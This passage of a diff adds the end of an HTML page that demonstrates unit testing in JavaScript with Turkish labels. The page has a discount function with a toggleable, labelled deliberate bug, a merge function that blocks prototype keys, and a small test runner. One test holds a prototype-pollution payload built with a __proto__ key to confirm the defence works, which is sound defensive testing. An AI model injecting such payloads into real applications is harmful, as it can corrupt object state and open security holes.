+                if (price < 0 || rate < 0 || rate > 1) throw new RangeError("Geçersiz fiyat veya indirim oranı");
+                if (injectBug) return price - rate; // Kasıtlı mantık hatası
+                return Number((price * (1 - rate)).toFixed(2));
+            }
+
+            function safeMerge(target, source) {
+                const blocked = new Set(["__proto__", "constructor", "prototype"]);
+                const result = { ...target };
+                for (const key of Object.keys(source)) {
+                    if (!blocked.has(key)) result[key] = source[key];
+                }
+                return result;
+            }
+
+            const expect = (actual) => ({
+                toBe(expected) {
+                    if (actual !== expected) throw new Error(`Beklenen: ${JSON.stringify(expected)}, Gelen: ${JSON.stringify(actual)}`);
+                },
+                toThrow(ErrorType) {
+                    let threw = false;
+                    try { actual(); } catch (err) { threw = err instanceof ErrorType; }
+                    if (!threw) throw new Error(`${ErrorType.name} fırlatılması bekleniyordu`);
+                }
+            });
+
+            function runTests() {
+                const tests = [
+                    {
+                        name: "calculateDiscount -> %20 indirimi doğru hesaplar (AAA)",
+                        fn() { expect(calculateDiscount(250, 0.2)).toBe(200); }
+                    },
+                    {
+                        name: "calculateDiscount -> negatif fiyatta RangeError fırlatır",
+                        fn() { expect(() => calculateDiscount(-10, 0.1)).toThrow(RangeError); }
+                    },
+                    {
+                        name: "safeMerge -> __proto__ anahtarını engelleyerek Prototype Pollution önler",
+                        fn() {
+                            const malicious = JSON.parse('{"__proto__":{"polluted":true},"role":"editor"}');
+                            const merged = safeMerge({ role: "viewer" }, malicious);
+                            expect(merged.role).toBe("editor");
+                            expect(({}).polluted).toBe(undefined);
+                        }
+                    }
+                ];
+
+                let passed = 0;
+                const lines = ["=== Mini Birim Test Koşucusu (AAA) ==="];
+                for (const t of tests) {
+                    try {
+                        t.fn();
+                        passed += 1;
+                        lines.push(`✔ PASS | ${t.name}`);
+                    } catch (err) {
+                        lines.push(`✖ FAIL | ${t.name}\n         Sebep: ${err.message}`);
+                    }
+                }
+                lines.push("--------------------------------------");
+                lines.push(`Özet: ${passed}/${tests.length} test geçti (${tests.length - passed} başarısız).`);
+                outputEl.textContent = lines.join("\n");
+            }
+
+            document.getElementById("test-run-all").addEventListener("click", runTests);
+            toggleBugBtn.addEventListener("click", () => {
+                injectBug = !injectBug;
+                toggleBugBtn.textContent = `Hata Enjeksiyonu: ${injectBug ? "AÇIK" : "KAPALI"}`;
+                runTests();
+            });
+        })();
+    </script>
+</body>
+
+</html>
